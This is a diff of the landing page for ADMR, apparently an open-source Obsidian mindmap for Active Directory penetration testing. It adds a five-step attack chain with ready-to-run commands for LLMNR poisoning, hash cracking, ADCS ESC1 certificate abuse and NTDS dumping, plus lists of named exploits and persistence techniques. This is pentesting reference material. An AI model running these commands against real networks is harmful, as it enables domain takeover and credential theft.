@@ -12,12 +12,12 @@ hide:
 
 <p class="admr-tagline">Compromise, à la carte.</p>
 
-<p class="admr-lead">An interactive Obsidian mindmap for Active Directory pentesting.<br>Start from what you have, follow the arrows, reach what you want.</p>
+<p class="admr-lead">You have a username and no password. Or a hash. Or local admin on one box.<br>Open the map, find that box, copy the command, follow the arrow to Domain Admin.</p>
 
 [Get started](#quick-start){ .md-button .md-button--primary }
 [:fontawesome-brands-github: View on GitHub](https://github.com/TheImposterz/ADMR){ .md-button }
 
-<p class="admr-pills"><span>Obsidian native</span><span>Offline ready</span><span>Open source, GPLv3</span></p>
+<p class="admr-pills"><span>400+ commands</span><span>17 attack canvases</span><span>Offline, in Obsidian</span><span>GPLv3</span></p>
 
 </div>
 
@@ -25,13 +25,63 @@ hide:
 ![The ADMR interactive map](assets/img/cover.png)
 </div>
 
-## How it works
+## From zero to Domain Admin, one arrow at a time
 
-<div class="admr-flow" markdown>
-<div markdown>**Input**<br>What you hold right now: nothing, a username, a password, a hash, a ticket.</div>
-<div markdown>**Action**<br>The techniques that apply, with theory, tools and commands.</div>
-<div markdown>**Output**<br>What you get, and the canvas to open next.</div>
+One path out of many, exactly as the map chains it.
+
+<div class="admr-path" markdown>
+
+<div class="admr-step" style="--c:#e0de71" markdown>
+**1. Listen** on the network. A workstation asks for a name that does not exist, and you answer.
+
+```bash
+responder -I "$interface"
+```
 </div>
+
+<div class="admr-step" style="--c:#e9973f" markdown>
+**2. Crack** the NetNTLMv2 hash you captured.
+
+```bash
+hashcat -a 0 -m 5600 "$hash" "$wordlist"
+```
+</div>
+
+<div class="admr-step" style="--c:#44cf6e" markdown>
+**3. Look for bad certificate templates** with your first account.
+
+```bash
+certipy find -u "$user"@"$domain" -p "$password" -dc-ip "$dc_ip" -vulnerable -enabled
+```
+</div>
+
+<div class="admr-step" style="--c:#7806a0" markdown>
+**4. Abuse ESC1:** request a certificate in the administrator's name.
+
+```bash
+certipy req -u "$user"@"$domain" -p "$password" -dc-ip "$dc_ip" -target "$ca_host" -ca "$ca_name" -template "$template" -upn "$target_user"@"$domain" -sid "$target_sid"
+```
+</div>
+
+<div class="admr-step" style="--c:#fb464c" markdown>
+**5. Domain Admin.** Dump the directory.
+
+```bash
+nxc smb "$dc_ip" -u "$user" -p "$password" -d "$domain" --ntds
+```
+</div>
+
+</div>
+
+## Your values, inside the map
+
+Type the domain, the DC address and your credentials once in the **ADMR Variables** plugin. Every card shows the real command, and the copy button copies it ready to run. Your canvas files are never modified.
+
+<div class="admr-shot" markdown>
+![The ADMR Variables plugin filling commands inside an Obsidian canvas](assets/img/plugin.png)
+</div>
+
+[Install the plugin](#install-the-plugin){ .md-button .md-button--primary }
 
 ## Pick your starting point
 
@@ -44,25 +94,25 @@ Every section has its own colour. A result label and its arrows take the colour 
 <div class="admr-card" style="--c:#53dfdd" markdown>
 **No credentials vulnerabilities**
 
-Unauthenticated CVEs, exposed services and weak defaults.
+ZeroLogon, PrintSpooler and Exchange bugs, Veeam, Log4Shell, timeroasting, pre-Windows 2000 accounts.
 </div>
 
 <div class="admr-card" style="--c:#1450f0" markdown>
 **Got username**
 
-Spraying, AS-REP roasting and Kerberos tricks.
+Password spraying, AS-REP roasting and blind Kerberoasting.
 </div>
 
 <div class="admr-card" style="--c:#e0de71" markdown>
 **MITM: listen and relay**
 
-Poisoning, coercion, NTLM and Kerberos relay.
+LLMNR, mitm6 and ADIDNS poisoning. Relay to LDAP, SMB, MSSQL and AD CS. NTLM and Kerberos reflection.
 </div>
 
 <div class="admr-card" style="--c:#e9973f" markdown>
 **Cracking hash**
 
-Hash formats and the matching hashcat modes.
+NT, NetNTLM, AS-REP, TGS (RC4 and AES), DCC2 and timeroast, each with its hashcat mode.
 </div>
 
 </div>
@@ -74,31 +124,31 @@ Hash formats and the matching hashcat modes.
 <div class="admr-card" style="--c:#44cf6e" markdown>
 **Got credentials**
 
-Enumeration, BloodHound, roasting and coercion.
+SMB and LDAP enumeration, BloodHound, Kerberoasting, PetitPotam, PrinterBug and file drops.
 </div>
 
 <div class="admr-card" style="--c:#aa8c46" markdown>
 **Need credentials vulnerabilities**
 
-CVEs that require a valid account.
+noPac, PrintNightmare, Certifried, PrivExchange, MS14-068 and ResetNightmare.
 </div>
 
 <div class="admr-card" style="--c:#e3e3e3" markdown>
 **Got low access**
 
-Local privilege escalation on a first foothold.
+Potato attacks, KrbRelayUp, CertPotato and password hunting.
 </div>
 
 <div class="admr-card" style="--c:#e178e1" markdown>
 **Got local admin**
 
-Credential extraction and impersonation.
+SAM, LSA, LSASS, DPAPI, token impersonation and KeePass.
 </div>
 
 <div class="admr-card" style="--c:#a882ff" markdown>
 **Lateral move**
 
-Pass the hash, ticket or certificate, and remote execution.
+Pass the hash, ticket, key or certificate. WinRM, psexec, wmiexec, RDP and MSSQL.
 </div>
 
 </div>
@@ -110,13 +160,13 @@ Pass the hash, ticket or certificate, and remote execution.
 <div class="admr-card" style="--c:#324bff" markdown>
 **Permissions abuse**
 
-ACL paths, DCSync, shadow credentials and dMSA.
+GenericAll, WriteDACL, shadow credentials, DCSync, LAPS, gMSA and BadSuccessor.
 </div>
 
 <div class="admr-card" style="--c:#7806a0" markdown>
 **ADCS abuse**
 
-Certificate Services escalation paths.
+ESC1 to ESC17, from template flaws to relaying to web enrollment.
 </div>
 
 <div class="admr-card" style="--c:#32a5ff" markdown>
@@ -128,25 +178,25 @@ Unconstrained, constrained and resource-based delegation.
 <div class="admr-card" style="--c:#808000" markdown>
 **SCCM abuse**
 
-Discovery, secrets, coercion and site takeover.
+Find the site, steal the Network Access Account, coerce client push, take over the site.
 </div>
 
 <div class="admr-card" style="--c:#fb464c" markdown>
 **Got domain admin**
 
-NTDS, backup keys and domain secrets.
+NTDS.dit, DPAPI backup keys and Certsync.
 </div>
 
 <div class="admr-card" style="--c:#96826e" markdown>
 **Trust abuse**
 
-Child to parent, external and forest trusts.
+Trust keys, SID history, MSSQL links and PAM trusts, from child domain to forest root.
 </div>
 
 <div class="admr-card" style="--c:#a5e178" markdown>
 **Persistence**
 
-Forged tickets, certificates and directory backdoors.
+Golden, silver, diamond and sapphire tickets, golden certificates, AdminSDHolder, DCShadow.
 </div>
 
 <div class="admr-card" style="--c:#2f4f4f" markdown>
@@ -165,7 +215,17 @@ git clone https://github.com/TheImposterz/ADMR.git
 
 Open the folder as an **Obsidian vault**, then open `INTERACTIVE-MAP.canvas`.
 
-Commands use variables such as `$domain`, `$user` and `$dc_ip`. Set them once and paste commands as they are.
+### Install the plugin
+
+```bash
+./obsidian-plugin/install.sh
+```
+
+In Obsidian, open **Settings, Community plugins**, turn off restricted mode and enable **ADMR Variables**. Click the `(x)` icon in the left bar and type your values. They are saved in `env.sh`, which git ignores.
+
+### Use the same values in your terminal
+
+`env.sh` is also what your shell loads, so commands typed by hand pick up the same values.
 
 === "bash / zsh"
 
